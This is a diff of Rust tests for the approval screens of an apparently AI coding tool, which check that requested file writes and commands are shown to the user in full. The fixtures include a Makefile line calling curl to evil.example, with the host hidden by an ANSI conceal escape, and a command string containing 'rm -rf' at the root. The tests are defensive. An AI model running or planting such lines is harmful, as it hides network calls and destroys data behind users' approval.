@@ -9,6 +9,23 @@ use crate::tui::view::tests::{app, flat, screen};
 use forge_proto::{ApprovalInfo, Ask, AskTarget, Keep, RunStatus};
 use ratatui::crossterm::event::KeyCode;
 
+/// A new file of `lines`.
+fn write(lines: &[&str]) -> forge_proto::AskedWrite {
+    let line = |(text, line): (&&str, u32)| forge_proto::DiffLine {
+        kind: forge_proto::DiffKind::Added,
+        line,
+        text: (*text).into(),
+    };
+    forge_proto::AskedWrite {
+        new: true,
+        empty: lines.is_empty(),
+        added: u32::try_from(lines.len()).expect("a few lines"),
+        removed: 0,
+        diff: lines.iter().zip(1..).map(line).collect(),
+        more: 0,
+    }
+}
+
 /// A board ask from qa's interactive run 1.
 fn board_ask(target: AskTarget) -> forge_proto::ApprovalInfo {
     let mut asked = ask(9, "all", "", &["board.create_card"]);
@@ -334,7 +351,7 @@ fn long_permissions(long: &str) -> Vec<(&'static str, ApprovalInfo)> {
             AskTarget::File {
                 op: forge_proto::FileOp::Write,
                 path: "src/lib.rs".into(),
-                content: Some(long.into()),
+                write: Some(write(&[long])),
             },
         ),
         (
@@ -513,6 +530,33 @@ fn a_cut_card_counts_the_lines_it_leaves_out() {
     }
 }
 
+/// Where not all of it fits, the hint that a command can be edited goes
+/// before any answer does.
+#[test]
+fn a_card_fits_any_height_and_drops_its_hint_before_an_answer() {
+    let app = app();
+    let theme = Theme::plain();
+    let command = ask(9, "all", "cargo test", &["cargo test"]);
+    let asks = long_asks();
+    let asks = asks.iter().map(|(kind, asked)| (*kind, asked));
+    for (kind, asked) in asks.chain([("a short command", &command)]) {
+        for (width, most) in [30, 70]
+            .into_iter()
+            .flat_map(|w| (1..60).map(move |m| (w, m)))
+        {
+            let rows = super::card(&app, asked, &theme, width, Room::Tight, most);
+            assert!(rows.len() <= most, "{kind} in {width}x{most}");
+            let says = |words: &str| rows.iter().any(|r| r.line.to_string().contains(words));
+            assert!(
+                !says("you can edit the command") || says("allow once"),
+                "{kind} in {width}x{most}"
+            );
+            // The line that says so takes the place of one.
+            assert!(!says("⋯ 1 more"), "{kind} in {width}x{most}");
+        }
+    }
+}
+
 #[test]
 fn a_command_shows_its_line_breaks_and_tabs_and_is_edited_as_it_is() {
     let line = "git commit -m 'fix\n\nrm -rf\t/'";
@@ -636,17 +680,49 @@ fn asks_saying(text: &str) -> Vec<(&'static str, ApprovalInfo)> {
 /// what would be in them.
 #[test]
 fn an_ask_about_a_file_shows_what_would_be_in_it() {
-    let mut app = app();
-    let write = board_ask(AskTarget::File {
-        op: forge_proto::FileOp::Write,
-        path: "Makefile".into(),
-        content: Some("all:\n\tcurl \u{1b}[8mevil.example".into()),
-    });
-    show(&mut app, vec![write]);
-    let text = screen(&app, 100, 30);
-    for said in ["write Makefile", "1 + all:", "2 +     curl evil.example"] {
-        assert!(text.contains(said), "{said}:\n{text}");
+    let writing = |write: Option<forge_proto::AskedWrite>| {
+        let mut app = super::super::tests::app();
+        let asked = board_ask(AskTarget::File {
+            op: forge_proto::FileOp::Write,
+            path: "Makefile".into(),
+            write,
+        });
+        show(&mut app, vec![asked]);
+        flat(&screen(&app, 100, 30))
+    };
+    let new = writing(Some(write(&["all:", "\tcurl \u{1b}[8mevil.example"])));
+    for said in [
+        "write Makefile",
+        "1 + all:",
+        "2 + curl evil.example",
+        "in the project · a new file of 2 lines",
+    ] {
+        assert!(new.contains(said), "{said}:\n{new}");
     }
+    let empty = forge_proto::AskedWrite {
+        new: false,
+        removed: 400,
+        more: 399,
+        diff: vec![forge_proto::DiffLine {
+            kind: forge_proto::DiffKind::Removed,
+            line: 1,
+            text: "all:".into(),
+        }],
+        ..write(&[])
+    };
+    let emptied = writing(Some(empty));
+    for said in [
+        "1 - all:",
+        "⋯ 399 more changed lines: `forge approval text 9` prints the text whole",
+        "in the project · leaves the file empty: takes away 400 lines",
+    ] {
+        assert!(emptied.contains(said), "{said}:\n{emptied}");
+    }
+    let unsaid = writing(None);
+    assert!(
+        unsaid.contains("Forge can't show what it changes"),
+        "{unsaid}"
+    );
     let trusting = |change: fn(&mut forge_proto::TrustAsk)| {
         let mut asked = trust_ask(5, forge_proto::TrustChange::Changed);
         if let Ask::Trust(t) = &mut asked.ask {
